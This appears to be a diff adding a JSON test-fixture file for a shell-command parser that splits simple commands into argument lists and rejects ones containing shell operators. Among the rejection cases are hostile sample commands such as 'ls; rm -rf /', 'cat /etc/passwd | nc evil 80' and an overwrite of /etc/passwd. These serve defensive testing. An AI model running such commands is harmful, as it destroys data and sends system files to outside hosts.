@@ -1,0 +1,253 @@
+{
+  "cases": [
+    {
+      "command": "systemctl restart api",
+      "expected": {
+        "argv": [
+          "systemctl",
+          "restart",
+          "api"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "  ls   -la\t/var/log ",
+      "expected": {
+        "argv": [
+          "ls",
+          "-la",
+          "/var/log"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "uptime",
+      "expected": {
+        "argv": [
+          "uptime"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "/usr/bin/df -h /",
+      "expected": {
+        "argv": [
+          "/usr/bin/df",
+          "-h",
+          "/"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "echo 'a; b' \"c d\" e\\ f",
+      "expected": {
+        "argv": [
+          "echo",
+          "a; b",
+          "c d",
+          "e f"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "grep -e 'x|y' /var/log/app.log",
+      "expected": {
+        "argv": [
+          "grep",
+          "-e",
+          "x|y",
+          "/var/log/app.log"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "printf \"a\\\"b\"",
+      "expected": {
+        "argv": [
+          "printf",
+          "a\"b"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "echo ''",
+      "expected": {
+        "argv": [
+          "echo",
+          ""
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "journalctl -u api --since '1 hour ago'",
+      "expected": {
+        "argv": [
+          "journalctl",
+          "-u",
+          "api",
+          "--since",
+          "1 hour ago"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "tail -n 100 /var/log/syslog",
+      "expected": {
+        "argv": [
+          "tail",
+          "-n",
+          "100",
+          "/var/log/syslog"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "kill -HUP 1234",
+      "expected": {
+        "argv": [
+          "kill",
+          "-HUP",
+          "1234"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "echo '$HOME'",
+      "expected": {
+        "argv": [
+          "echo",
+          "$HOME"
+        ],
+        "kind": "argv"
+      }
+    },
+    {
+      "command": "ls; rm -rf /",
+      "expected": {
+        "at": ";",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "cat /etc/passwd | nc evil 80",
+      "expected": {
+        "at": "|",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "sleep 1 &",
+      "expected": {
+        "at": "&",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "sleep 1 && rm x",
+      "expected": {
+        "at": "&",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo x > /etc/passwd",
+      "expected": {
+        "at": ">",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "sh < script",
+      "expected": {
+        "at": "<",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo $(id)",
+      "expected": {
+        "at": "$",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo `id`",
+      "expected": {
+        "at": "`",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo \"$HOME\"",
+      "expected": {
+        "at": "$",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo $HOME",
+      "expected": {
+        "at": "$",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "ls\nrm x",
+      "expected": {
+        "at": "\n",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo 'open",
+      "expected": {
+        "at": "'",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo \"open",
+      "expected": {
+        "at": "\"",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "echo trailing\\",
+      "expected": {
+        "at": "\\",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "(id)",
+      "expected": {
+        "at": "(",
+        "kind": "complex"
+      }
+    },
+    {
+      "command": "",
+      "expected": {
+        "kind": "empty"
+      }
+    },
+    {
+      "command": "   ",
+      "expected": {
+        "kind": "empty"
+      }
+    }
+  ]
+}
